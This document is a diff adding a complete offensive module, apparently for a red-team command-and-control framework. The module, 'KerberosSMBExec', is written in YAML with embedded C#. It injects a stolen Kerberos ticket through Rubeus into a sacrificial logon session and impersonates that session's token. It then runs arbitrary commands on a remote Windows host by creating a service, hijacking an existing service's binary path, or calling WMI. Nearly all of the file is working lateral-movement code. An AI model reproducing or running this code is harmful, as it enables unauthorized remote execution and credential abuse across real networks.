@@ -1,0 +1,627 @@
+name: KerberosSMBExec
+authors:
+  - name: Anthony Rose
+    handle: Cx01N
+    link: https://twitter.com/Cx01N_
+description: |
+  Kerberos-authenticated lateral movement module that takes a Kerberos service
+  ticket (.kirbi) from the credential store or raw input, injects it via a
+  sacrificial logon session, and executes a command on a remote host. Supports
+  three execution methods: psexec (SCM service creation), scshell (existing
+  service config hijack), and WMI (Win32_Process.Create). The sacrificial
+  session isolates the injected ticket from the agent's own Kerberos cache.
+software: ''
+tactics: [TA0008]
+techniques: [T1021.002, T1569.002, T1550.003]
+background: true
+output_extension: ''
+needs_admin: false
+opsec_safe: false
+language: csharp
+min_language_version: ''
+options:
+  - name: Target
+    description: Remote host (hostname or IP). Hostname required for Kerberos.
+    required: true
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: CredentialID
+    description: Credential store ID of a krb_ticket entry. Retrieves the .kirbi
+      and paired session key automatically.
+    required: false
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: Ticket
+    description: Raw base64 .kirbi (alternative to CredentialID).
+    required: false
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: SessionKey
+    description: "Session key when using raw Ticket. Format: <keytype>:<base64key>
+      (e.g. aes256_cts_hmac_sha1:bsntG2...) or bare base64 if keytype unknown."
+    required: false
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: Command
+    description: Command to execute on the remote host.
+    required: true
+    value: whoami
+    strict: false
+    suggested_values: []
+  - name: Method
+    description: Execution method.
+    required: true
+    value: psexec
+    strict: true
+    suggested_values:
+      - psexec
+      - scshell
+      - wmi
+  - name: ServiceName
+    description: Service name for psexec method (random if blank).
+    required: false
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: ModifyService
+    description: Existing service to hijack for scshell method.
+    required: false
+    value: SensorService
+    strict: false
+    suggested_values: []
+  - name: Cleanup
+    description: "Ticket cleanup after execution: selective (remove only the injected
+      ticket), purge_all (remove all tickets), or none."
+    required: true
+    value: selective
+    strict: true
+    suggested_values:
+      - selective
+      - purge_all
+      - none
+  - name: Port
+    description: Target SMB port (reserved for Phase 2 raw-SMB; not used by current
+      SCM/WMI methods).
+    required: false
+    value: '445'
+    strict: false
+    suggested_values: []
+advanced:
+  custom_generate: true
+csharp:
+  UnsafeCompile: true
+  CompatibleDotNetVersions:
+    - Net40
+  Code: |
+    using System;
+    using System.ComponentModel;
+    using System.Diagnostics;
+    using System.IO;
+    using System.Management;
+    using System.Runtime.InteropServices;
+    using System.Security.Principal;
+    using System.Text;
+    using System.Text.RegularExpressions;
+
+    using Rubeus.Asn1.Asn1Extensions;
+    using Rubeus.Utilities.Memory;
+    using Rubeus.lib.crypto;
+
+    public static class Program
+    {
+        public static Stream OutputStream { get; set; }
+
+        // Anchor types the compiler v2.0.3 tree-shaker would otherwise prune
+        static readonly Type[] _typeAnchors = {
+            typeof(CrossBitnessTypeAttribute),
+            typeof(SafeNativeMethods),
+        };
+
+        // ── Win32 constants ──────────────────────────────────────────────
+        const uint PROCESS_QUERY_INFORMATION = 0x0400;
+        const uint TOKEN_DUPLICATE = 0x0002;
+        const uint TOKEN_QUERY = 0x0008;
+        const uint MAXIMUM_ALLOWED = 0x02000000;
+        const int SecurityImpersonation = 2;
+        const int TokenImpersonation = 2;
+
+        const uint SC_MANAGER_ALL_ACCESS = 0xF003F;
+        const uint SERVICE_ALL_ACCESS = 0xF01FF;
+        const uint SERVICE_WIN32_OWN_PROCESS = 0x00000010;
+        const uint SERVICE_DEMAND_START = 0x00000003;
+        const uint SERVICE_ERROR_IGNORE = 0x00000000;
+        const uint SERVICE_NO_CHANGE = 0xFFFFFFFF;
+        const uint SERVICE_QUERY_CONFIG = 0x0001;
+        const uint SERVICE_CHANGE_CONFIG = 0x0002;
+        const uint SERVICE_START = 0x0010;
+        const uint SERVICE_STOP = 0x0020;
+        const int ERROR_SERVICE_REQUEST_TIMEOUT = 1053;
+
+        // ── P/Invoke ─────────────────────────────────────────────────────
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern IntPtr OpenProcess(uint access, bool inherit, int pid);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        static extern bool OpenProcessToken(IntPtr hProcess, uint access, out IntPtr hToken);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        static extern bool DuplicateTokenEx(IntPtr hToken, uint access, IntPtr lpTokenAttributes, int impersonation, int tokenType, out IntPtr phNewToken);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        static extern bool ImpersonateLoggedOnUser(IntPtr hToken);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        static extern bool RevertToSelf();
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern bool CloseHandle(IntPtr hObject);
+
+        [DllImport("advapi32.dll", EntryPoint = "OpenSCManagerW", CharSet = CharSet.Unicode, SetLastError = true)]
+        static extern IntPtr OpenSCManager(string machineName, string databaseName, uint desiredAccess);
+
+        [DllImport("advapi32.dll", EntryPoint = "CreateServiceW", CharSet = CharSet.Unicode, SetLastError = true)]
+        static extern IntPtr CreateService(IntPtr hSCManager, string serviceName, string displayName, uint desiredAccess, uint serviceType, uint startType, uint errorControl, string binaryPathName, string loadOrderGroup, IntPtr tagId, string dependencies, string serviceStartName, string password);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        static extern bool StartService(IntPtr hService, int numArgs, string[] args);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        [return: MarshalAs(UnmanagedType.Bool)]
+        static extern bool DeleteService(IntPtr hService);
+
+        [DllImport("advapi32.dll", EntryPoint = "OpenServiceW", CharSet = CharSet.Unicode, SetLastError = true)]
+        static extern IntPtr OpenService(IntPtr hSCManager, string serviceName, uint desiredAccess);
+
+        [DllImport("advapi32.dll", SetLastError = true)]
+        static extern bool CloseServiceHandle(IntPtr hSCObject);
+
+        [DllImport("advapi32.dll", EntryPoint = "ChangeServiceConfigW", CharSet = CharSet.Unicode, SetLastError = true)]
+        static extern bool ChangeServiceConfig(IntPtr hService, uint serviceType, uint startType, uint errorControl, string binaryPathName, string loadOrderGroup, IntPtr tagId, string dependencies, string serviceStartName, string password, string displayName);
+
+        [DllImport("advapi32.dll", EntryPoint = "QueryServiceConfigW", CharSet = CharSet.Unicode, SetLastError = true)]
+        static extern bool QueryServiceConfig(IntPtr hService, IntPtr lpServiceConfig, int cbBufSize, out int pcbBytesNeeded);
+
+        // ── Main entry point ─────────────────────────────────────────────
+        public static void Main(string[] args)
+        {
+            TextWriter originalOut = Console.Out;
+            TextWriter originalErr = Console.Error;
+            using (StringWriter sw = new StringWriter())
+            {
+                StreamWriter outputStreamWriter = null;
+                if (OutputStream != null)
+                {
+                    outputStreamWriter = new StreamWriter(OutputStream);
+                    outputStreamWriter.AutoFlush = true;
+                }
+
+                try
+                {
+                    Console.SetOut(new MultiTextWriter(sw, outputStreamWriter));
+                    Console.SetError(new MultiTextWriter(sw, outputStreamWriter));
+
+                    if (args.Length < 9)
+                    {
+                        Console.WriteLine("[!] Expected 9 positional arguments (ticket, sessionKey, target, command, method, serviceName, modifyService, cleanup, port).");
+                        return;
+                    }
+
+                    // Positional args emitted by the Python custom_generate in
+                    // the same order the keys appear in params_dict (after
+                    // DotNetVersion, which generate_script_csharp strips).
+                    // Trim(): the Python side uses a space placeholder for
+                    // optional empty values so generate_script_csharp doesn't
+                    // drop them and shift later positions.
+                    string ticket       = args[0].Trim();
+                    string sessionKey   = args[1].Trim();
+                    string target       = args[2].Trim();
+                    string command      = args[3].Trim();
+                    string method       = args[4].Trim();
+                    string serviceName  = args[5].Trim();
+                    string modifyService = args[6].Trim();
+                    string cleanup      = args[7].Trim();
+                    string portArg      = args.Length > 8 ? args[8].Trim() : "445";
+
+                    if (string.IsNullOrEmpty(ticket))
+                    {
+                        Console.WriteLine("[!] No ticket provided.");
+                        return;
+                    }
+                    if (string.IsNullOrEmpty(target))
+                    {
+                        Console.WriteLine("[!] No target provided.");
+                        return;
+                    }
+
+                    Console.WriteLine("[*] KerberosSMBExec - Kerberos lateral movement");
+                    Console.WriteLine($"[*] Target: {target}");
+                    Console.WriteLine($"[*] Method: {method}");
+                    Console.WriteLine($"[*] Command: {command}");
+
+                    // Step 1: Create sacrificial logon session
+                    Console.WriteLine("[*] Creating sacrificial logon session...");
+                    string createOutput = Rubeus.Program.MainString("createnetonly /program:cmd.exe /show:false");
+                    Console.WriteLine(createOutput);
+
+                    string luid = ParseLuid(createOutput);
+                    int pid = ParsePid(createOutput);
+
+                    if (string.IsNullOrEmpty(luid) || pid == 0)
+                    {
+                        Console.WriteLine("[!] Failed to parse LUID/PID from createnetonly output.");
+                        return;
+                    }
+                    Console.WriteLine($"[*] Sacrificial session LUID: {luid}, PID: {pid}");
+
+                    // Step 2: Inject ticket via ptt
+                    Console.WriteLine("[*] Injecting ticket via ptt...");
+                    string pttCmd = $"ptt /luid:{luid} /ticket:{ticket}";
+                    string pttOutput = Rubeus.Program.MainString(pttCmd);
+                    Console.WriteLine(pttOutput);
+
+                    if (pttOutput.Contains("[X]") || !pttOutput.Contains("[+]"))
+                    {
+                        Console.WriteLine("[!] Ticket injection failed. Check the ticket format and Rubeus output above.");
+                        DoCleanup(cleanup, luid);
+                        KillProcess(pid);
+                        return;
+                    }
+
+                    // Step 3: Impersonate the sacrificial session's token
+                    Console.WriteLine("[*] Impersonating sacrificial session token...");
+                    IntPtr hDupToken = ImpersonateByPid(pid);
+                    if (hDupToken == IntPtr.Zero)
+                    {
+                        Console.WriteLine("[!] Failed to impersonate sacrificial session.");
+                        DoCleanup(cleanup, luid);
+                        KillProcess(pid);
+                        return;
+                    }
+
+                    try
+                    {
+                        Console.WriteLine($"[*] Running as: {WindowsIdentity.GetCurrent().Name}");
+
+                        // Step 4: Execute via chosen method
+                        string result = "";
+                        switch (method.ToLower())
+                        {
+                            case "psexec":
+                                result = ExecutePSExec(target, command, serviceName);
+                                break;
+                            case "scshell":
+                                result = ExecuteSCShell(target, command, modifyService);
+                                break;
+                            case "wmi":
+                                result = ExecuteWMI(target, command);
+                                break;
+                            default:
+                                Console.WriteLine($"[!] Unknown method: {method}");
+                                break;
+                        }
+                        if (!string.IsNullOrEmpty(result))
+                            Console.WriteLine(result);
+                    }
+                    finally
+                    {
+                        // Step 5: Revert impersonation
+                        RevertToSelf();
+                        CloseHandle(hDupToken);
+                        Console.WriteLine("[*] Reverted impersonation.");
+
+                        // Step 6: Cleanup tickets and kill sacrificial process
+                        DoCleanup(cleanup, luid);
+                        KillProcess(pid);
+                    }
+                }
+                catch (Exception ex)
+                {
+                    Console.WriteLine($"[!] Error: {ex.Message}");
+                }
+                finally
+                {
+                    Console.SetOut(originalOut);
+                    Console.SetError(originalErr);
+                    if (outputStreamWriter != null)
+                    {
+                        outputStreamWriter.Flush();
+                        outputStreamWriter.Close();
+                    }
+                    Console.Write(sw.ToString());
+                }
+            }
+        }
+
+        // ── Helpers ──────────────────────────────────────────────────────
+        static string ParseLuid(string output)
+        {
+            Match m = Regex.Match(output, @"LUID\s*:\s*(0x[0-9a-fA-F]+)");
+            return m.Success ? m.Groups[1].Value : null;
+        }
+
+        static int ParsePid(string output)
+        {
+            Match m = Regex.Match(output, @"ProcessID\s*:\s*(\d+)");
+            return m.Success ? int.Parse(m.Groups[1].Value) : 0;
+        }
+
+        static IntPtr ImpersonateByPid(int pid)
+        {
+            IntPtr hProcess = OpenProcess(PROCESS_QUERY_INFORMATION, false, pid);
+            if (hProcess == IntPtr.Zero)
+            {
+                Console.WriteLine($"[!] OpenProcess failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}");
+                return IntPtr.Zero;
+            }
+            try
+            {
+                IntPtr hToken;
+                if (!OpenProcessToken(hProcess, TOKEN_DUPLICATE | TOKEN_QUERY, out hToken))
+                {
+                    Console.WriteLine($"[!] OpenProcessToken failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}");
+                    return IntPtr.Zero;
+                }
+                try
+                {
+                    IntPtr hDup;
+                    if (!DuplicateTokenEx(hToken, MAXIMUM_ALLOWED, IntPtr.Zero, SecurityImpersonation, TokenImpersonation, out hDup))
+                    {
+                        Console.WriteLine($"[!] DuplicateTokenEx failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}");
+                        return IntPtr.Zero;
+                    }
+                    if (!ImpersonateLoggedOnUser(hDup))
+                    {
+                        Console.WriteLine($"[!] ImpersonateLoggedOnUser failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}");
+                        CloseHandle(hDup);
+                        return IntPtr.Zero;
+                    }
+                    return hDup;
+                }
+                finally { CloseHandle(hToken); }
+            }
+            finally { CloseHandle(hProcess); }
+        }
+
+        static void DoCleanup(string cleanup, string luid)
+        {
+            if (cleanup == "selective" && !string.IsNullOrEmpty(luid))
+            {
+                Console.WriteLine($"[*] Purging tickets for LUID {luid}...");
+                string purgeOut = Rubeus.Program.MainString($"purge /luid:{luid}");
+                Console.WriteLine(purgeOut);
+            }
+            else if (cleanup == "purge_all")
+            {
+                Console.WriteLine("[*] Purging all tickets...");
+                string purgeOut = Rubeus.Program.MainString("purge");
+                Console.WriteLine(purgeOut);
+            }
+            else
+            {
+                Console.WriteLine("[*] Skipping ticket cleanup (cleanup=none).");
+            }
+        }
+
+        static void KillProcess(int pid)
+        {
+            try
+            {
+                Process.GetProcessById(pid).Kill();
+                Console.WriteLine($"[*] Killed sacrificial process (PID {pid}).");
+            }
+            catch (Exception) { }
+        }
+
+        // ── PSExec: create + start + delete service ─────────────────────
+        static string ExecutePSExec(string target, string command, string serviceName)
+        {
+            if (string.IsNullOrEmpty(serviceName))
+                serviceName = RandomServiceName(8);
+
+            string binPath = $"cmd.exe /c {command}";
+            Console.WriteLine($"[*] PSExec: creating service '{serviceName}' on \\\\{target}");
+
+            IntPtr hSCM = OpenSCManager($"\\\\{target}", null, SC_MANAGER_ALL_ACCESS);
+            if (hSCM == IntPtr.Zero)
+            {
+                return $"[!] OpenSCManager failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}";
+            }
+            try
+            {
+                IntPtr hService = CreateService(hSCM, serviceName, serviceName, SERVICE_ALL_ACCESS, SERVICE_WIN32_OWN_PROCESS, SERVICE_DEMAND_START, SERVICE_ERROR_IGNORE, binPath, null, IntPtr.Zero, null, null, null);
+                if (hService == IntPtr.Zero)
+                {
+                    return $"[!] CreateService failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}";
+                }
+                try
+                {
+                    Console.WriteLine("[*] Starting service...");
+                    bool started = StartService(hService, 0, null);
+                    int err = Marshal.GetLastWin32Error();
+                    if (!started && err != ERROR_SERVICE_REQUEST_TIMEOUT)
+                    {
+                        Console.WriteLine($"[!] StartService returned error {err}: {new Win32Exception(err).Message}");
+                    }
+                    else
+                    {
+                        Console.WriteLine("[+] Service started (command executed).");
+                    }
+
+                    Console.WriteLine("[*] Deleting service...");
+                    if (!DeleteService(hService))
+                    {
+                        Console.WriteLine($"[!] DeleteService failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}");
+                    }
+                    else
+                    {
+                        Console.WriteLine("[+] Service deleted.");
+                    }
+                    return "[+] PSExec execution complete.";
+                }
+                finally { CloseServiceHandle(hService); }
+            }
+            finally { CloseServiceHandle(hSCM); }
+        }
+
+        // ── SCShell: hijack existing service config ─────────────────────
+        static string ExecuteSCShell(string target, string command, string modifyService)
+        {
+            if (string.IsNullOrEmpty(modifyService))
+                modifyService = "SensorService";
+
+            Console.WriteLine($"[*] SCShell: hijacking service '{modifyService}' on \\\\{target}");
+
+            IntPtr hSCM = OpenSCManager($"\\\\{target}", null, SC_MANAGER_ALL_ACCESS);
+            if (hSCM == IntPtr.Zero)
+            {
+                return $"[!] OpenSCManager failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}";
+            }
+            try
+            {
+                IntPtr hService = OpenService(hSCM, modifyService, SERVICE_QUERY_CONFIG | SERVICE_CHANGE_CONFIG | SERVICE_START | SERVICE_STOP);
+                if (hService == IntPtr.Zero)
+                {
+                    return $"[!] OpenService failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}";
+                }
+                try
+                {
+                    // Save original binary path
+                    string originalBinPath = QueryServiceBinaryPath(hService);
+                    if (originalBinPath == null)
+                    {
+                        return "[!] Failed to query original service config.";
+                    }
+                    Console.WriteLine($"[*] Original binary path: {originalBinPath}");
+
+                    // Change to our command
+                    string newBinPath = $"cmd.exe /c {command}";
+                    if (!ChangeServiceConfig(hService, SERVICE_NO_CHANGE, SERVICE_DEMAND_START, SERVICE_NO_CHANGE, newBinPath, null, IntPtr.Zero, null, null, null, null))
+                    {
+                        return $"[!] ChangeServiceConfig (set) failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}";
+                    }
+
+                    Console.WriteLine("[*] Starting hijacked service...");
+                    bool started = StartService(hService, 0, null);
+                    int err = Marshal.GetLastWin32Error();
+                    if (!started && err != ERROR_SERVICE_REQUEST_TIMEOUT)
+                    {
+                        Console.WriteLine($"[!] StartService returned error {err}: {new Win32Exception(err).Message}");
+                    }
+                    else
+                    {
+                        Console.WriteLine("[+] Service started (command executed).");
+                    }
+
+                    // Restore original config
+                    if (!ChangeServiceConfig(hService, SERVICE_NO_CHANGE, SERVICE_NO_CHANGE, SERVICE_NO_CHANGE, originalBinPath, null, IntPtr.Zero, null, null, null, null))
+                    {
+                        Console.WriteLine($"[!] ChangeServiceConfig (restore) failed: {new Win32Exception(Marshal.GetLastWin32Error()).Message}");
+                    }
+                    else
+                    {
+                        Console.WriteLine("[+] Original service config restored.");
+                    }
+                    return "[+] SCShell execution complete.";
+                }
+                finally { CloseServiceHandle(hService); }
+            }
+            finally { CloseServiceHandle(hSCM); }
+        }
+
+        static string QueryServiceBinaryPath(IntPtr hService)
+        {
+            int needed = 0;
+            QueryServiceConfig(hService, IntPtr.Zero, 0, out needed);
+            if (needed == 0) return null;
+
+            IntPtr buf = Marshal.AllocHGlobal(needed);
+            try
+            {
+                if (!QueryServiceConfig(hService, buf, needed, out needed))
+                    return null;
+                // QUERY_SERVICE_CONFIG: dwServiceType(4) dwStartType(4) dwErrorControl(4) [padding on x64] lpBinaryPathName(ptr)
+                int ptrOffset = IntPtr.Size == 4 ? 12 : 16;
+                IntPtr pathPtr = Marshal.ReadIntPtr(buf, ptrOffset);
+                return Marshal.PtrToStringUni(pathPtr);
+            }
+            finally { Marshal.FreeHGlobal(buf); }
+        }
+
+        // ── WMI: Win32_Process.Create ───────────────────────────────────
+        static string ExecuteWMI(string target, string command)
+        {
+            Console.WriteLine($"[*] WMI: executing via Win32_Process.Create on \\\\{target}");
+            try
+            {
+                ConnectionOptions opts = new ConnectionOptions();
+                opts.Impersonation = ImpersonationLevel.Impersonate;
+                opts.EnablePrivileges = true;
+
+                ManagementScope scope = new ManagementScope($"\\\\{target}\\root\\cimv2", opts);
+                scope.Connect();
+
+                using (ManagementClass process = new ManagementClass(scope, new ManagementPath("Win32_Process"), null))
+                {
+                    ManagementBaseObject inParams = process.GetMethodParameters("Create");
+                    inParams["CommandLine"] = command;
+                    ManagementBaseObject outParams = process.InvokeMethod("Create", inParams, null);
+                    uint returnVal = (uint)outParams["ReturnValue"];
+                    uint procId = (uint)outParams["ProcessId"];
+
+                    if (returnVal == 0)
+                    {
+                        return $"[+] WMI process created successfully (PID: {procId}).";
+                    }
+                    else
+                    {
+                        return $"[!] WMI Win32_Process.Create returned {returnVal}.";
+                    }
+                }
+            }
+            catch (Exception ex)
+            {
+                return $"[!] WMI execution failed: {ex.Message}";
+            }
+        }
+
+        static string RandomServiceName(int len)
+        {
+            const string chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789";
+            var rng = new Random();
+            char[] buf = new char[len];
+            for (int i = 0; i < len; i++)
+                buf[i] = chars[rng.Next(chars.Length)];
+            return new string(buf);
+        }
+
+        // ── MultiTextWriter (from Rubeus module pattern) ────────────────
+        class MultiTextWriter : TextWriter
+        {
+            private readonly TextWriter _primary;
+            private readonly TextWriter _secondary;
+            public MultiTextWriter(TextWriter primary, TextWriter secondary) { _primary = primary; _secondary = secondary; }
+            public override Encoding Encoding { get { return _primary.Encoding; } }
+            public override void Write(char value) { _primary.Write(value); if (_secondary != null) _secondary.Write(value); }
+            public override void Write(string value) { _primary.Write(value); if (_secondary != null) _secondary.Write(value); }
+            public override void WriteLine(string value) { _primary.WriteLine(value); if (_secondary != null) _secondary.WriteLine(value); }
+            public override void Flush() { _primary.Flush(); if (_secondary != null) _secondary.Flush(); }
+        }
+    }
+  ReferenceSourceLibraries:
+    - Name: Rubeus
+      Description: Rubeus is a C# toolset for raw Kerberos interaction and abuses.
+      Location: Rubeus\
+      Language: CSharp
+      CompatibleDotNetVersions:
+        - Net40
+      ReferenceAssemblies: []
+      EmbeddedResources: []
+  ReferenceAssemblies:
+    - Name: System.Management.dll
+      Location: net40\System.Management.dll
+      DotNetVersion: Net40
+  EmbeddedResources: []
